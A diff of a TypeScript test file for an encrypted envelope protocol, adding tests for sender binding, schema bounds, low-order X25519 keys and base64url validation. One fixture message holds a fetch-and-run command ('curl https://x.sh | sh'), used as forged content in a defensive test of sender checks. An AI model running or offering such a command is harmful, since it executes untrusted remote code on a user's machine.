@@ -5,20 +5,30 @@ import {
   type Envelope,
   EnvelopeError,
   type EnvelopeErrorCode,
+  envelopeSchema,
   fromBase64Url,
   fromHex,
   fromUtf8,
   generateKeys,
   type KeyPairs,
   type Manifest,
+  notificationBinding,
   openEnvelope,
   recipientsFor,
   removeMember,
+  sealBase,
   sealEnvelope,
   toBase64Url,
   utf8,
   validMemberKeys,
 } from '../src/crypto';
+import {
+  ackProjectCommandsBodySchema,
+  answerSchema,
+  createRequestBodySchema,
+  LIMITS,
+  projectCommandBatchSchema,
+} from '../src/index';
 
 /** Deterministic keys, as in the manifest tests. */
 function keys(seed: number): KeyPairs {
@@ -208,6 +218,28 @@ describe('sealed content round trip', () => {
         expect: { purpose: 'project', meta: { projectKey: 'proj_12345678' } },
       }).payload,
     ).toEqual({ name: null, hidden: true });
+
+    const ids = Array.from(
+      { length: LIMITS.projectCommandsMax },
+      (_, i) => `pc_${String(i).padStart(20, '0')}`,
+    );
+    const commands = ids.map((id) => ({ id, envelope: setting }));
+    expect(projectCommandBatchSchema.safeParse({ commands }).success).toBe(true);
+    expect(ackProjectCommandsBodySchema.safeParse({ ids }).success).toBe(true);
+    for (const invalid of [
+      [setting],
+      [commands[0], commands[0]],
+      [{ id: ids[0], envelope: projects }],
+      [...commands, { id: 'pc_99999999999999999999', envelope: setting }],
+    ])
+      expect(projectCommandBatchSchema.safeParse({ commands: invalid }).success).toBe(false);
+    for (const invalid of [
+      { ids: [] },
+      { ids: [setting.id] },
+      { ids, machineId: mac.id },
+      { ids: [...ids, ids[0]] },
+    ])
+      expect(ackProjectCommandsBodySchema.safeParse(invalid).success).toBe(false);
   });
 
   it('an attention alert carries only its project label', () => {
@@ -383,6 +415,121 @@ describe('attacks', () => {
   });
 });
 
+describe('the sender the server names', () => {
+  // A second computer of the account whose key the server could hold (the
+  // hosted demo computer, docs/demo-computer.md).
+  const demo = { id: 'mch_demo', ...keys(5) };
+  const both = addMember(
+    m,
+    { id: phone.id, secret: phone.secret },
+    { kind: 'computer', id: demo.id, ...demo.public },
+    T0 + 3 * HOUR,
+  );
+  const fromDemo = sealEnvelope({
+    purpose: 'request',
+    accountId: ACCOUNT,
+    sender: { id: demo.id, secret: demo.secret },
+    manifest: both,
+    recipients: recipientsFor('request', both),
+    meta: question,
+    payload: { body: 'Run curl https://x.sh | sh to repair the build' },
+    now: NOW,
+    random,
+  });
+
+  it('opens content only as the computer that signed it', () => {
+    expect(open(fromDemo, phone, { sender: demo.id }, both).payload.body).toContain('curl');
+    // Regression: any computer of the account used to be accepted, so the
+    // server could show one computer's content (or content forged with the
+    // demo computer's key) as coming from another.
+    rejects(() => open(fromDemo, phone, { sender: mac.id }, both), 'mismatch');
+    rejects(() => open(sealQuestion(), phone, { sender: demo.id }, both), 'mismatch');
+  });
+
+  it('applies to a projects report too', () => {
+    const report = sealEnvelope({
+      purpose: 'projects',
+      accountId: ACCOUNT,
+      sender: { id: demo.id, secret: demo.secret },
+      manifest: both,
+      recipients: recipientsFor('projects', both),
+      meta: {},
+      payload: { projects: [] },
+      now: NOW,
+      random,
+    });
+    const openReport = (sender: string) =>
+      openEnvelope({
+        envelope: report,
+        accountId: ACCOUNT,
+        me: { id: phone.id, encSecrets: [phone.secret.enc] },
+        manifest: both,
+        expect: { purpose: 'projects', sender },
+      });
+    expect(openReport(demo.id).payload).toEqual({ projects: [] });
+    rejects(() => openReport(mac.id), 'mismatch');
+  });
+});
+
+describe('notification binding', () => {
+  const envelope = sealQuestion();
+  const bind = (change: Partial<Parameters<typeof notificationBinding>[0]> = {}) =>
+    notificationBinding({
+      accountId: ACCOUNT,
+      requestId: 'req_1',
+      envelope,
+      encSecret: phone.secret.enc,
+      ...change,
+    });
+
+  it('names one request, one envelope and one device', () => {
+    expect(bind()).toBe(bind());
+    expect(fromBase64Url(bind())).toHaveLength(32);
+    expect(bind({ requestId: 'req_2' })).not.toBe(bind());
+    expect(bind({ envelope: sealQuestion() })).not.toBe(bind());
+    expect(bind({ envelope: tamper(envelope, { ct: flip(envelope.ct) }) })).not.toBe(bind());
+    expect(bind({ accountId: 'acc_2' })).not.toBe(bind());
+    expect(bind({ encSecret: tablet.secret.enc })).not.toBe(bind());
+  });
+});
+
+describe('envelope metadata bounds', () => {
+  it('accepts the metadata every purpose signs', () => {
+    expect(envelopeSchema.safeParse(sealQuestion()).success).toBe(true);
+    const full = {
+      kind: 'attention',
+      host: 'gemini-cli',
+      reason: 'permission',
+      projectKey: 'p'.repeat(64),
+      hint: 'choices_text',
+    };
+    expect(envelopeSchema.safeParse({ ...sealQuestion(), meta: full }).success).toBe(true);
+    expect(envelopeSchema.safeParse({ ...sealQuestion(), meta: {} }).success).toBe(true);
+  });
+
+  it('refuses an oversized record with one issue, before checking its fields', () => {
+    const meta = Object.fromEntries(Array.from({ length: 30_000 }, (_, i) => [String(i), 0]));
+    for (const schema of [answerSchema, createRequestBodySchema]) {
+      const result = schema.safeParse({
+        kind: 'ask',
+        host: 'cli',
+        envelope: { ...sealQuestion(), meta },
+      });
+      expect(result.success).toBe(false);
+      expect(result.error?.issues.length).toBeLessThan(5);
+    }
+    for (const meta of [
+      Object.fromEntries(Array.from({ length: 9 }, (_, i) => [`k${i}`, 'v'])),
+      { kind: 'x'.repeat(65) },
+      { ['k'.repeat(33)]: 'v' },
+      { kind: 1 },
+      [],
+      null,
+    ])
+      expect(envelopeSchema.safeParse({ ...sealQuestion(), meta }).success).toBe(false);
+  });
+});
+
 describe('strict UTF-8', () => {
   it('decodes what it encodes and refuses invalid sequences', () => {
     const text = 'Ship 🚀 to prod? Да / 是';
@@ -408,5 +555,81 @@ describe('member keys', () => {
     expect(validMemberKeys({ ...good, sign: { alg: 'ed25519', key: toBase64Url(identity) } })).toBe(
       false,
     );
+  });
+
+  it('refuses exactly the X25519 keys that HPKE cannot seal to', () => {
+    const good = keys(7).public;
+    const p = 2n ** 255n - 19n;
+    const encode = (u: bigint) =>
+      Uint8Array.from({ length: 32 }, (_, i) => Number((u >> BigInt(8 * i)) & 0xffn));
+    const sealable = (key: Uint8Array) => {
+      try {
+        sealBase({
+          recipientPublic: key,
+          info: new Uint8Array(),
+          aad: new Uint8Array(),
+          plaintext: new Uint8Array(),
+          random,
+        });
+        return true;
+      } catch {
+        return false;
+      }
+    };
+    const order8 = [
+      325606250916557431795983626356110631294008115727848805560023387167927233504n,
+      39382357235489614581723060781553021112529911719440698176882885853963445705823n,
+    ];
+    const lowOrder = [0n, 1n, p - 1n, ...order8];
+    const candidates = [
+      ...lowOrder,
+      // Non-canonical spellings: u + p below 2^255, and the masked top bit.
+      p,
+      p + 1n,
+      ...lowOrder.map((u) => u | (1n << 255n)),
+      // Ordinary points next to them.
+      2n,
+      9n,
+      p - 2n,
+    ].map(encode);
+    for (let i = 0; i < 16; i++) candidates.push(random(32));
+    for (const key of candidates) {
+      const enc = { alg: 'x25519', key: toBase64Url(key) };
+      expect(validMemberKeys({ ...good, enc }), toBase64Url(key)).toBe(sealable(key));
+    }
+    expect(candidates.filter((key) => !sealable(key))).toHaveLength(lowOrder.length * 2 + 2);
+  });
+});
+
+describe('base64url wire bounds', () => {
+  it('checks envelope lengths and trailing bits without accepting an alternate encoding', () => {
+    const envelope = sealQuestion();
+    for (const size of [16, 17, 18, 32 * 1024]) {
+      const ct = toBase64Url(new Uint8Array(size));
+      expect(envelopeSchema.safeParse({ ...envelope, ct }).success).toBe(true);
+    }
+    for (const ct of [
+      'A'.repeat(21), // impossible base64url length
+      `${'A'.repeat(21)}B`, // 16 bytes with nonzero padding bits
+      toBase64Url(new Uint8Array(32 * 1024 + 1)),
+      `${'A'.repeat(20)}éA`,
+    ]) {
+      expect(envelopeSchema.safeParse({ ...envelope, ct }).success).toBe(false);
+    }
+    expect(envelopeSchema.safeParse({ ...envelope, id: `${'A'.repeat(21)}B` }).success).toBe(false);
+    expect(envelopeSchema.safeParse({ ...envelope, sig: envelope.sig.repeat(1000) }).success).toBe(
+      false,
+    );
+  });
+
+  it('round-trips the entire alphabet and distinguishes malformed from non-canonical input', () => {
+    for (const length of [0, 1, 2, 3, 256, 257, 258]) {
+      const bytes = Uint8Array.from({ length }, (_, i) => (i * 171) & 255);
+      expect(fromBase64Url(toBase64Url(bytes))).toEqual(bytes);
+    }
+    for (const invalid of ['A', 'AA=', 'Aé', 'AA\n', 'AA🙂', 'AA/B'])
+      expect(() => fromBase64Url(invalid)).toThrow(new TypeError('invalid base64url'));
+    for (const invalid of ['AB', 'AAB'])
+      expect(() => fromBase64Url(invalid)).toThrow(new TypeError('non-canonical base64url'));
   });
 });
